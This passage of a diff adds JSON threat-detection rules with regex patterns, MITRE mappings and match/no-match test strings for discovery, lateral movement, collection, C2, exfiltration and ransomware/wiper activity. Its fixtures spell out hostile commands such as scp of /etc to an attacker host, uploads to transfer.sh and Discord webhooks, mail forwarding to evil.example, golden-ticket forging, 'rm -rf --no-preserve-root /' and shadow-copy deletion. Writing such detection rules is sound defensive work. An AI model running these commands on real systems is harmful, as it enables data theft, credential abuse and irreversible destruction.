+        "discovery",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "{\"eventName\":\"GetAccountAuthorizationDetails\",\"userIdentity\":{\"arn\":\"arn:aws:iam::1:user/x\"}}",
+          "{\"eventName\":\"ListBuckets\"}"
+        ],
+        "no_match": [
+          "{\"eventName\":\"PutObject\"}"
+        ]
+      }
+    },
+    {
+      "id": "ENT-DSC-006",
+      "name": "Security software discovery",
+      "description": "Checking which security products are installed before acting.",
+      "severity": "Low",
+      "category": "Discovery",
+      "pattern": "(?:wmic\\s+/namespace:\\\\\\\\root\\\\securitycenter2\\s+path\\s+antivirusproduct|Get-WmiObject\\s+-Namespace\\s+root\\\\SecurityCenter2|tasklist\\s*(?:/svc)?\\s*\\|\\s*findstr\\s+/i\\s+(?:\"?(?:defender|crowdstrike|sentinel|carbon|cylance|sophos|symantec))|ps\\s+aux\\s*\\|\\s*grep\\s+-i\\s+(?:falcon|wazuh|ossec|auditd|osquery))",
+      "event_types": [
+        "windows_event",
+        "sysmon",
+        "linux_syslog",
+        "auditd"
+      ],
+      "mitre": [
+        "T1518.001"
+      ],
+      "tags": [
+        "discovery",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "CommandLine:wmic /namespace:\\\\root\\securitycenter2 path antivirusproduct get displayname",
+          "bash: ps aux | grep -i falcon"
+        ],
+        "no_match": [
+          "bash: ps aux | grep nginx"
+        ]
+      }
+    },
+    {
+      "id": "ENT-DSC-007",
+      "name": "Network share and permission discovery",
+      "description": "Enumeration of SMB/NFS shares.",
+      "severity": "Low",
+      "category": "Discovery",
+      "pattern": "(?:net\\s+share\\b[^\\n]{0,20}(?:\\\\\\\\|\\|)|net\\s+view\\s+\\\\\\\\\\S+\\s+/all|Invoke-ShareFinder|Get-SmbShare\\s+-|smbclient\\s+-L\\s+|showmount\\s+-e\\s+\\S+|enum4linux)",
+      "event_types": [
+        "windows_event",
+        "sysmon",
+        "linux_syslog",
+        "auditd"
+      ],
+      "mitre": [
+        "T1135"
+      ],
+      "tags": [
+        "discovery",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "CommandLine:net view \\\\fs01 /all",
+          "bash: smbclient -L //10.0.0.5",
+          "bash: showmount -e 10.0.0.5"
+        ],
+        "no_match": [
+          "CommandLine:net use"
+        ]
+      }
+    },
+    {
+      "id": "ENT-LAT-002",
+      "name": "RDP logon from internal workstation or after failures",
+      "description": "Interactive remote-desktop logon; review source, time and account.",
+      "severity": "Medium",
+      "category": "Lateral Movement",
+      "pattern": "(?:EventID:4624\\b[^\\n]{0,200}LogonType:\\s*10\\b|EventID:1149\\b|EventID:21\\b[^\\n]{0,100}Remote Desktop Services|\\bxfreerdp\\b|\\bmstsc(?:\\.exe)?\\s+/v:)",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1021.001"
+      ],
+      "tags": [
+        "lateral-movement",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "EventID:4624 LogonType:10 TargetUserName:svc_sql IpAddress:10.4.4.20",
+          "CommandLine:mstsc /v:srv02"
+        ],
+        "no_match": [
+          "EventID:4624 LogonType:2 TargetUserName:alice"
+        ]
+      }
+    },
+    {
+      "id": "ENT-LAT-004",
+      "name": "SSH lateral movement with agent forwarding or key reuse",
+      "description": "Internal-to-internal SSH hops with forwarding or as root.",
+      "severity": "Medium",
+      "category": "Lateral Movement",
+      "pattern": "(?:ssh\\s+-A\\s+\\S+@\\S+|ssh\\s+-o\\s+StrictHostKeyChecking=no\\s+[^\\n]{0,60}@10\\.|sshd\\[\\d+\\]:\\s+Accepted publickey for root from (?:10\\.|192\\.168\\.|172\\.(?:1[6-9]|2\\d|3[01])\\.))",
+      "event_types": [
+        "linux_syslog",
+        "auditd"
+      ],
+      "mitre": [
+        "T1021.004"
+      ],
+      "tags": [
+        "lateral-movement",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "bash: ssh -A deploy@10.0.5.20",
+          "sshd[812]: Accepted publickey for root from 10.0.5.9 port 51122 ssh2"
+        ],
+        "no_match": [
+          "sshd[812]: Accepted publickey for deploy from 203.0.113.9 port 51122 ssh2"
+        ]
+      }
+    },
+    {
+      "id": "ENT-LAT-005",
+      "name": "DCOM / WinRM remote command execution",
+      "description": "PowerShell remoting / DCOM execution on another host.",
+      "severity": "High",
+      "category": "Lateral Movement",
+      "pattern": "(?:Invoke-Command\\s+-ComputerName\\s+\\S+|Enter-PSSession\\s+-ComputerName|winrs(?:\\.exe)?\\s+-r:\\S+|\\[(?:activator)\\]::CreateInstance\\(\\[type\\]::GetTypeFromProgID\\(\"MMC20\\.Application\"|ShellWindows[^\\n]{0,60}Document\\.Application|EventID:91\\b[^\\n]{0,60}WSMan|wsmprovhost\\.exe)",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1021.003",
+        "T1021.006"
+      ],
+      "tags": [
+        "lateral-movement",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "CommandLine:Invoke-Command -ComputerName SRV02 -ScriptBlock { whoami }",
+          "CommandLine:winrs -r:srv02 ipconfig",
+          "ParentImage:C:\\Windows\\System32\\wsmprovhost.exe"
+        ],
+        "no_match": [
+          "CommandLine:Get-Command"
+        ]
+      }
+    },
+    {
+      "id": "ENT-LAT-006",
+      "name": "Admin-share file copy to remote host",
+      "description": "Tool transfer or share access over administrative shares.",
+      "severity": "Medium",
+      "category": "Lateral Movement",
+      "pattern": "(?:(?:copy|xcopy|robocopy|move)\\s+[^\\n]{0,80}\\\\\\\\\\S+\\\\(?:c|admin|ipc)\\$\\\\|net\\s+use\\s+\\\\\\\\\\S+\\\\(?:c|admin)\\$|EventID:5140\\b[^\\n]{0,200}ShareName:\\s*\\\\\\\\\\*\\\\(?:ADMIN\\$|C\\$))",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1021.002",
+        "T1570"
+      ],
+      "tags": [
+        "lateral-movement",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "CommandLine:copy C:\\Temp\\a.exe \\\\srv02\\C$\\Windows\\Temp\\",
+          "EventID:5140 ShareName:\\\\*\\ADMIN$ IpAddress:10.4.4.20 SubjectUserName:admin2"
+        ],
+        "no_match": [
+          "EventID:5140 ShareName:\\\\*\\Public IpAddress:10.4.4.20"
+        ]
+      }
+    },
+    {
+      "id": "ENT-LAT-007",
+      "name": "Pass-the-ticket / forged Kerberos ticket",
+      "description": "Forged or injected Kerberos tickets.",
+      "severity": "Critical",
+      "category": "Lateral Movement",
+      "pattern": "(?:kerberos::(?:ptt|golden|silver)|Rubeus(?:\\.exe)?\\s+(?:ptt|golden|silver|s4u)|ticketer\\.py|EventID:4769\\b[^\\n]{0,200}TicketOptions:\\s*0x40810000[^\\n]{0,200}TicketEncryptionType:\\s*0x(?:17|1)\\b[^\\n]{0,100}ServiceName:\\s*krbtgt)",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1550.003",
+        "T1558.001"
+      ],
+      "tags": [
+        "lateral-movement",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "mimikatz # kerberos::golden /user:admin /domain:corp /sid:S-1-5-21 /krbtgt:abc",
+          "CommandLine:Rubeus.exe ptt /ticket:doIF"
+        ],
+        "no_match": [
+          "CommandLine:klist"
+        ]
+      }
+    },
+    {
+      "id": "ENT-COL-001",
+      "name": "Archive created in staging path",
+      "description": "Password-protected or staged archives of data directories.",
+      "severity": "Medium",
+      "category": "Collection",
+      "pattern": "(?:(?:7z|7za|7zr)(?:\\.exe)?\\s+a\\s+[^\\n]{0,60}(?:-p\\S+|-mhe)|rar(?:\\.exe)?\\s+a\\s+[^\\n]{0,60}-hp\\S*|zip\\s+-(?:e|P)\\s*\\S*\\s+\\S+\\.zip|tar\\s+-?[cz]+f?\\s+\\S*(?:/tmp|/var/tmp|/dev/shm)/\\S+\\.(?:tar|tgz|gz)\\s+/(?:home|etc|var/www|opt)|Compress-Archive\\s+[^\\n]{0,80}-DestinationPath\\s+[^\\n]{0,60}\\\\(?:temp|public|programdata)\\\\)",
+      "event_types": [
+        "windows_event",
+        "sysmon",
+        "linux_syslog",
+        "auditd"
+      ],
+      "mitre": [
+        "T1560.001",
+        "T1074.001"
+      ],
+      "tags": [
+        "collection",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "CommandLine:7z.exe a -pS3cret C:\\Users\\Public\\d.7z C:\\Finance\\*",
+          "bash: tar czf /tmp/h.tgz /home",
+          "CommandLine:Compress-Archive -Path C:\\HR -DestinationPath C:\\Users\\Public\\hr.zip"
+        ],
+        "no_match": [
+          "bash: tar xzf backup.tgz -C /restore"
+        ]
+      }
+    },
+    {
+      "id": "ENT-COL-002",
+      "name": "Screen / audio / clipboard capture",
+      "description": "Desktop, audio or clipboard recording.",
+      "severity": "Medium",
+      "category": "Collection",
+      "pattern": "(?:\\bGet-Clipboard\\b[^\\n]{0,60}(?:while|foreach|>>|Out-File)|CopyFromScreen\\(|\\bxwd\\s+-root\\b|\\bscrot\\b[^\\n]{0,40}(?:/tmp|-d\\s+\\d+)|\\bffmpeg\\s+[^\\n]{0,60}-f\\s+(?:gdigrab|x11grab|alsa|dshow)\\b)",
+      "event_types": [
+        "windows_event",
+        "sysmon",
+        "linux_syslog",
+        "auditd"
+      ],
+      "mitre": [
+        "T1113",
+        "T1115",
+        "T1123"
+      ],
+      "tags": [
+        "collection",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "CommandLine:powershell -c \"[System.Drawing.Graphics]::FromImage($b).CopyFromScreen(0,0,0,0,$s)\"",
+          "bash: ffmpeg -f x11grab -i :0 /tmp/s.mp4"
+        ],
+        "no_match": [
+          "bash: ffmpeg -i in.mp4 out.mp4"
+        ]
+      }
+    },
+    {
+      "id": "ENT-COL-003",
+      "name": "Keylogger behavior",
+      "description": "Keystroke capture API or tool use.",
+      "severity": "High",
+      "category": "Collection",
+      "pattern": "(?:\\bGetAsyncKeyState\\b|\\bSetWindowsHookEx(?:A|W)?\\b[^\\n]{0,40}(?:WH_KEYBOARD|13)|\\bGet-Keystrokes\\b|\\blogkeys\\b|\\bpam_tty_audit\\b[^\\n]{0,60}enable=\\*|(?:open|read)\\w*\\s+/dev/input/event\\d+(?![^\\n]*comm=(?:Xorg|X|gnome-shell|libinput|systemd-logind|kwin\\w*|mutter)))",
+      "event_types": [
+        "windows_event",
+        "sysmon",
+        "linux_syslog",
+        "auditd"
+      ],
+      "mitre": [
+        "T1056.001"
+      ],
+      "tags": [
+        "collection",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "CommandLine:powershell Import-Module .\\Get-Keystrokes.ps1",
+          "auditd: open /dev/input/event3 by uid=1000 comm=klg"
+        ],
+        "no_match": [
+          "auditd: open /dev/null by comm=bash"
+        ]
+      }
+    },
+    {
+      "id": "ENT-COL-004",
+      "name": "Mailbox collection or forwarding rule",
+      "description": "Mail auto-forwarding or mailbox export, a common BEC technique.",
+      "severity": "High",
+      "category": "Collection",
+      "pattern": "(?:New-InboxRule\\s+[^\\n]{0,120}(?:-ForwardTo|-RedirectTo|-ForwardAsAttachmentTo)|Set-Mailbox\\s+[^\\n]{0,60}-ForwardingSmtpAddress|\"Operation\"\\s*:\\s*\"(?:New-InboxRule|Set-InboxRule|Set-Mailbox|UpdateInboxRules|Add-MailboxPermission)\"|New-MailboxExportRequest)",
+      "event_types": [
+        "o365",
+        "exchange"
+      ],
+      "mitre": [
+        "T1114.003",
+        "T1114.002"
+      ],
+      "tags": [
+        "collection",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "{\"Operation\":\"New-InboxRule\",\"Parameters\":[{\"Name\":\"ForwardTo\",\"Value\":\"x@evil.example\"}]}",
+          "CommandLine:Set-Mailbox cfo -ForwardingSmtpAddress x@evil.example"
+        ],
+        "no_match": [
+          "{\"Operation\":\"MailItemsAccessed\"}"
+        ]
+      }
+    },
+    {
+      "id": "ENT-COL-005",
+      "name": "Bulk cloud storage download / listing",
+      "description": "Mass pull of cloud storage objects.",
+      "severity": "Medium",
+      "category": "Collection",
+      "pattern": "(?:aws\\s+s3\\s+(?:sync|cp)\\s+s3://\\S+\\s+\\S+\\s+--recursive|aws\\s+s3\\s+sync\\s+s3://|azcopy\\s+(?:copy|sync)\\s+['\"]?https://\\S+\\.blob\\.core\\.windows\\.net|gsutil\\s+(?:-m\\s+)?(?:cp|rsync)\\s+-r\\s+gs://|rclone\\s+(?:copy|sync)\\s+\\S+:)",
+      "event_types": [
+        "linux_syslog",
+        "auditd",
+        "cloudtrail",
+        "azure_activity",
+        "o365"
+      ],
+      "mitre": [
+        "T1530"
+      ],
+      "tags": [
+        "collection",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "bash: aws s3 sync s3://corp-finance ./loot",
+          "bash: rclone copy s3:corp-data /tmp/out"
+        ],
+        "no_match": [
+          "bash: aws s3 ls"
+        ]
+      }
+    },
+    {
+      "id": "ENT-C2-001",
+      "name": "Known C2 framework default artifact",
+      "description": "Default URIs and named pipes of popular C2 frameworks.",
+      "severity": "Critical",
+      "category": "Command and Control",
+      "pattern": "(?:/(?:submit\\.php\\?id=\\d+|__utm\\.gif|ptj|pixel\\.gif\\?[a-z]=\\d+|jquery-3\\.3\\.1\\.min\\.js)\\s+HTTP|cobalt\\s?strike|\\bbeacon\\s+(?:checkin|callback|sleep)\\b|\\.cobaltstrike\\.beacon_keys|\\\\\\\\\\.\\\\pipe\\\\(?:msagent_[0-9a-f]{2}|MSSE-\\d{3,4}-server|postex_[0-9a-f]{4}|status_[0-9a-f]{2}))",
+      "event_types": [
+        "http",
+        "web_access",
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1071.001",
+        "T1573"
+      ],
+      "tags": [
+        "command-and-control",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "198.51.100.9 - - [10/Oct/2025:10:00:00 +0000] \"GET /submit.php?id=4471 HTTP/1.1\" 200 12",
+          "EventID:17 PipeName:\\\\.\\pipe\\MSSE-1234-server Image:C:\\x.exe",
+          "EventID:17 PipeName:\\\\.\\pipe\\msagent_4a"
+        ],
+        "no_match": [
+          "198.51.100.9 - - [10/Oct/2025:10:00:00 +0000] \"GET /index.php?id=4471 HTTP/1.1\" 200 12"
+        ]
+      }
+    },
+    {
+      "id": "ENT-C2-002",
+      "name": "DNS tunneling indicators",
+      "description": "Very long or deeply nested DNS labels, TXT-heavy lookups and tunnelling tools.",
+      "severity": "High",
+      "category": "Command and Control",
+      "pattern": "(?:query:\\s*[a-z0-9]{40,}\\.[a-z0-9\\-]+\\.[a-z]{2,}|\\b(?:iodine|dnscat2?|dns2tcp|dnstt|dnsexfiltrator)\\b|query:\\s*(?:[a-z0-9]{3,}\\.){5,}[a-z0-9\\-]+\\.[a-z]{2,}\\s+IN\\s+TXT)",
+      "event_types": [
+        "dns"
+      ],
+      "mitre": [
+        "T1071.004",
+        "T1048.003"
+      ],
+      "tags": [
+        "command-and-control",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "named[812]: client 10.0.0.9#5353: query: aGVsbG8gd29ybGQgdGhpcyBpcyBsb25nIGVuY29kZWQgZGF0YQ00.t.evil.example IN TXT +",
+          "bash: dnscat2 --dns domain=t.evil.example"
+        ],
+        "no_match": [
+          "named[812]: client 10.0.0.9#5353: query: www.example.com IN A +"
+        ]
+      }
+    },
+    {
+      "id": "ENT-C2-003",
+      "name": "Beaconing user-agent or fixed-interval tool",
+      "description": "Scripting-library or obsolete browser user-agent from internal hosts: low-fidelity, correlate with beacon timing.",
+      "severity": "Medium",
+      "category": "Command and Control",
+      "pattern": "(?:\"(?:Mozilla/4\\.0 \\(compatible; MSIE (?:6|7|8)\\.0; Windows NT 5\\.1[^\"]{0,40}\\)|python-requests/[\\d.]+|Go-http-client/[\\d.]+|curl/[\\d.]+|Wget/[\\d.]+|PowerShell/[\\d.]+|WinHttp\\.WinHttpRequest\\.5\\.1)\"\\s*$)",
+      "event_types": [
+        "http",
+        "web_access"
+      ],
+      "mitre": [
+        "T1071.001",
+        "T1132"
+      ],
+      "tags": [
+        "command-and-control",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "10.0.0.9 - - [10/Oct/2025:10:00:00 +0000] \"POST /api/v1/check HTTP/1.1\" 200 12 \"-\" \"python-requests/2.31.0\"",
+          "10.0.0.9 - - [10/Oct/2025:10:00:00 +0000] \"GET /a HTTP/1.1\" 200 12 \"-\" \"Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)\""
+        ],
+        "no_match": [
+          "10.0.0.9 - - [10/Oct/2025:10:00:00 +0000] \"GET /a HTTP/1.1\" 200 12 \"-\" \"Mozilla/5.0 (Windows NT 10.0) Chrome/120.0\""
+        ]
+      }
+    },
+    {
+      "id": "ENT-C2-005",
+      "name": "Remote-access tool installed or launched",
+      "description": "Dual-use remote administration software; verify it is authorized.",
+      "severity": "Medium",
+      "category": "Command and Control",
+      "pattern": "(?:\\b(?:anydesk|teamviewer|ammyy|screenconnect|connectwise\\s*control|splashtop|rustdesk|atera|netsupport\\s*manager|meshagent|ngrok(?:\\.exe)?)\\b[^\\n]{0,60}(?:\\.exe|start|install|--service|authtoken|connect))",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1219"
+      ],
+      "tags": [
+        "command-and-control",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "CommandLine:AnyDesk.exe --install \"C:\\ProgramData\\AnyDesk\" --silent",
+          "CommandLine:ngrok.exe authtoken 2abc",
+          "CommandLine:ScreenConnect.ClientService.exe"
+        ],
+        "no_match": [
+          "CommandLine:notepad.exe teamviewer_notes.txt"
+        ]
+      }
+    },
+    {
+      "id": "ENT-C2-006",
+      "name": "Reverse tunnel / port forward established",
+      "description": "Tunnelling that bypasses perimeter controls.",
+      "severity": "High",
+      "category": "Command and Control",
+      "pattern": "(?:ssh\\s+[^\\n]{0,60}-[RD]\\s*\\d+[:\\s][^\\n]{0,60}@|ssh\\s+-N\\s+[^\\n]{0,60}-[LR]\\s|netsh\\s+interface\\s+portproxy\\s+add\\s+v4tov4|\\bchisel\\s+(?:client|server)\\b|\\bfrpc?\\b\\s+-c\\b|\\bplink(?:\\.exe)?\\s+[^\\n]{0,60}-R\\s+\\d+|\\bsocat\\s+[^\\n]{0,60}TCP(?:4|6)?-LISTEN:\\d+[^\\n]{0,60}TCP(?:4|6)?:)",
+      "event_types": [
+        "windows_event",
+        "sysmon",
+        "linux_syslog",
+        "auditd"
+      ],
+      "mitre": [
+        "T1572",
+        "T1090.001"
+      ],
+      "tags": [
+        "command-and-control",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "bash: ssh -N -R 8080:localhost:22 user@203.0.113.4",
+          "CommandLine:netsh interface portproxy add v4tov4 listenport=8443 connectaddress=10.0.0.9 connectport=3389",
+          "bash: chisel client 203.0.113.4:8000 R:socks"
+        ],
+        "no_match": [
+          "bash: ssh user@203.0.113.4"
+        ]
+      }
+    },
+    {
+      "id": "ENT-C2-007",
+      "name": "Outbound connection to non-standard port by script engine",
+      "description": "Interpreter process connecting to classic backdoor ports.",
+      "severity": "Medium",
+      "category": "Command and Control",
+      "pattern": "(?:(?:powershell|pwsh|python[23]?|perl|ruby|node)(?:\\.exe)?[^\\n]{0,60}(?:DestinationPort|dport|dpt)[:=]\\s*(?:4444|1337|31337|8888|9001|6666|5555)\\b)",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1571"
+      ],
+      "tags": [
+        "command-and-control",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "EventID:3 Image:C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe DestinationPort:4444 DestinationIp:203.0.113.4"
+        ],
+        "no_match": [
+          "EventID:3 Image:C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe DestinationPort:443"
+        ]
+      }
+    },
+    {
+      "id": "ENT-EXF-001",
+      "name": "Upload to public file-sharing or paste service",
+      "description": "Data pushed to an external sharing/webhook service.",
+      "severity": "High",
+      "category": "Exfiltration",
+      "pattern": "(?:(?:curl|wget|Invoke-WebRequest|iwr|Invoke-RestMethod|irm)\\s+[^\\n]{0,160}(?:-F|--form|--upload-file|-T|-Method\\s+Post|-d\\s+@)[^\\n]{0,160}(?:transfer\\.sh|file\\.io|anonfiles|gofile\\.io|mega\\.nz|pastebin\\.com|temp\\.sh|bashupload\\.com|0x0\\.st|webhook\\.site|discord(?:app)?\\.com/api/webhooks)|rclone\\s+(?:copy|sync)\\s+\\S+\\s+(?:mega|dropbox|gdrive|b2):)",
+      "event_types": [
+        "windows_event",
+        "sysmon",
+        "linux_syslog",
+        "auditd"
+      ],
+      "mitre": [
+        "T1567.002",
+        "T1567"
+      ],
+      "tags": [
+        "exfiltration",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "bash: curl --upload-file ./db.tgz https://transfer.sh/db.tgz",
+          "CommandLine:powershell iwr -Method Post -InFile C:\\a.zip https://discord.com/api/webhooks/1/abc",
+          "bash: rclone copy /data mega:loot"
+        ],
+        "no_match": [
+          "bash: curl https://api.corp.example/health"
+        ]
+      }
+    },
+    {
+      "id": "ENT-EXF-002",
+      "name": "Large outbound transfer by archive/database process",
+      "description": "Single flow with a very large outbound byte count (>= ~100 MB).",
+      "severity": "Medium",
+      "category": "Exfiltration",
+      "pattern": "(?:(?:bytes_out|bytesout|sent_bytes|BytesSent|out_bytes)\\s*[=:]\\s*\\d{9,}|(?:upload|transfer|egress)[^\\n]{0,40}(?:\\d{3,}\\s*(?:MB|GB)))",
+      "event_types": [
+        "firewall",
+        "proxy"
+      ],
+      "mitre": [
+        "T1041",
+        "T1030"
+      ],
+      "tags": [
+        "exfiltration",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "firewall: session end src=10.0.0.9 dst=203.0.113.4 bytes_out=2147483648",
+          "proxy: upload of 850 MB to 203.0.113.9"
+        ],
+        "no_match": [
+          "firewall: session end src=10.0.0.9 dst=203.0.113.4 bytes_out=1200"
+        ]
+      }
+    },
+    {
+      "id": "ENT-EXF-003",
+      "name": "Exfiltration over alternative protocol (ICMP/FTP/SMB tool)",
+      "description": "Data leaving by FTP/SCP/ICMP to an external address.",
+      "severity": "High",
+      "category": "Exfiltration",
+      "pattern": "(?:\\bftp\\s+-n\\s+\\S+\\s*<<|\\bcurl\\s+[^\\n]{0,60}-T\\s+\\S+\\s+ftp://|\\bscp\\s+-r\\s+/(?:etc|home|var/www|opt)\\S*\\s+\\S+@(?!10\\.|192\\.168\\.|172\\.(?:1[6-9]|2\\d|3[01])\\.)\\S+:|ping\\s+[^\\n]{0,30}-p\\s+[0-9a-f]{16,}|\\bptunnel\\b|\\bicmpsh\\b)",
+      "event_types": [
+        "linux_syslog",
+        "auditd"
+      ],
+      "mitre": [
+        "T1048"
+      ],
+      "tags": [
+        "exfiltration",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "bash: scp -r /etc/ attacker@203.0.113.4:/loot",
+          "bash: curl -T /tmp/h.tgz ftp://203.0.113.4/in/",
+          "bash: icmpsh -t 203.0.113.4"
+        ],
+        "no_match": [
+          "bash: scp -r /etc/nginx deploy@10.0.0.7:/backup"
+        ]
+      }
+    },
+    {
+      "id": "ENT-EXF-004",
+      "name": "Cloud storage made public or exported to external account",
+      "description": "Cloud data shared outside the account or exposed publicly.",
+      "severity": "High",
+      "category": "Exfiltration",
+      "pattern": "(?:\"eventName\"\\s*:\\s*\"(?:PutBucketAcl|PutBucketPolicy|PutObjectAcl|ModifySnapshotAttribute|ModifyImageAttribute|CreateSnapshot|ShareSnapshot|PutBucketPublicAccessBlock|DeleteBucketPublicAccessBlock)\"|\"operationName\"\\s*:\\s*\"Microsoft\\.Storage/storageAccounts/(?:write|listKeys/action)\")",
+      "event_types": [
+        "cloudtrail",
+        "azure_activity",
+        "o365"
+      ],
+      "mitre": [
+        "T1537",
+        "T1567.002"
+      ],
+      "tags": [
+        "exfiltration",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "{\"eventName\":\"ModifySnapshotAttribute\",\"requestParameters\":{\"createVolumePermission\":{\"add\":{\"items\":[{\"userId\":\"999999999999\"}]}}}}",
+          "{\"eventName\":\"PutBucketAcl\",\"requestParameters\":{\"AccessControlPolicy\":{\"grant\":\"AllUsers\"}}}"
+        ],
+        "no_match": [
+          "{\"eventName\":\"GetBucketAcl\"}"
+        ]
+      }
+    },
+    {
+      "id": "ENT-IMP-001",
+      "name": "Shadow copies or backups destroyed",
+      "description": "Recovery options destroyed: near-certain ransomware precursor.",
+      "severity": "Critical",
+      "category": "Impact",
+      "pattern": "(?:vssadmin(?:\\.exe)?\\s+delete\\s+shadows|wmic\\s+shadowcopy\\s+delete|bcdedit(?:\\.exe)?\\s+[^\\n]{0,60}(?:recoveryenabled\\s+no|bootstatuspolicy\\s+ignoreallfailures)|wbadmin(?:\\.exe)?\\s+delete\\s+(?:catalog|systemstatebackup|backup)|Get-WmiObject\\s+Win32_Shadowcopy\\s*\\|\\s*(?:ForEach-Object\\s*\\{\\s*)?\\$?_?\\.?Delete|resize\\s+shadowstorage\\s+/for=\\S+\\s+/on=\\S+\\s+/maxsize=(?:401MB|unbounded))",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1490"
+      ],
+      "tags": [
+        "impact",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "CommandLine:vssadmin delete shadows /all /quiet",
+          "CommandLine:wbadmin delete catalog -quiet",
+          "CommandLine:bcdedit /set {default} recoveryenabled no"
+        ],
+        "no_match": [
+          "CommandLine:vssadmin list shadows"
+        ]
+      }
+    },
+    {
+      "id": "ENT-IMP-002",
+      "name": "Ransomware indicators (ransom note / mass rename)",
+      "description": "Ransom-note file names or encrypted-file extensions.",
+      "severity": "Critical",
+      "category": "Impact",
+      "pattern": "(?:(?:README|HOW[_ -]?TO[_ -]?(?:DECRYPT|RECOVER|RESTORE)|DECRYPT[_ -]?(?:INSTRUCTIONS?|FILES?)|RESTORE[_ -]?(?:MY[_ -])?FILES|RECOVER[_ -]?YOUR[_ -]?FILES|_readme)[^\\n]{0,20}\\.(?:txt|html|hta)\\b|\\.(?:locked|crypt|crypted|encrypted|lockbit|conti|ryuk|royal|blackcat|akira|wncry|hive)\\b[^\\n]{0,60}(?:renamed|created|FileRename)|your files (?:have been|are) encrypted|all of your files)",
+      "event_types": [
+        "windows_event",
+        "sysmon",
+        "linux_syslog",
+        "auditd"
+      ],
+      "mitre": [
+        "T1486"
+      ],
+      "tags": [
+        "impact",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "EventID:11 TargetFilename:C:\\Users\\bob\\Desktop\\HOW_TO_DECRYPT_FILES.txt",
+          "EventID:11 TargetFilename:C:\\data\\q3.xlsx.lockbit created",
+          "file-integrity: new file /srv/share/README_RESTORE_FILES.html"
+        ],
+        "no_match": [
+          "EventID:11 TargetFilename:C:\\Users\\bob\\Desktop\\readme-notes.docx"
+        ]
+      }
+    },
+    {
+      "id": "ENT-IMP-003",
+      "name": "Disk wiper or destructive overwrite command",
+      "description": "Commands that irreversibly destroy disk contents.",
+      "severity": "Critical",
+      "category": "Impact",
+      "pattern": "(?:\\bdd\\s+if=/dev/(?:zero|urandom|random)\\s+of=/dev/(?:sd[a-z]|nvme\\d|vd[a-z]|xvd[a-z])|\\brm\\s+-rf?\\s+(?:--no-preserve-root\\s+)?/(?:\\s|$|\\*)|\\bmkfs(?:\\.\\w+)?\\s+/dev/(?:sd[a-z]|nvme\\d|vd[a-z])|\\bshred\\s+[^\\n]{0,30}-z\\s+[^\\n]{0,30}/dev/(?:sd|nvme)|cipher(?:\\.exe)?\\s+/w:\\S+|sdelete(?:64)?(?:\\.exe)?\\s+[^\\n]{0,30}-(?:p|z|c)\\s+[^\\n]{0,30}[A-Z]:\\\\|format(?:\\.com)?\\s+[A-Z]:\\s+/(?:fs|q|y))",
+      "event_types": [
+        "windows_event",
+        "sysmon",
+        "linux_syslog",
+        "auditd"
+      ],
+      "mitre": [
+        "T1485",
+        "T1561.001"
+      ],
+      "tags": [
+        "impact",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "bash: dd if=/dev/zero of=/dev/sda bs=1M",
+          "bash: rm -rf --no-preserve-root /",
+          "CommandLine:cipher /w:C:\\",
+          "bash: mkfs.ext4 /dev/sdb1"
+        ],
+        "no_match": [
+          "bash: rm -rf /tmp/build-cache"
+        ]
+      }
+    },
+    {
+      "id": "ENT-IMP-004",
+      "name": "Mass service shutdown before encryption",
+      "description": "Database/backup services stopped in bulk (encryption prep).",
+      "severity": "High",
+      "category": "Impact",
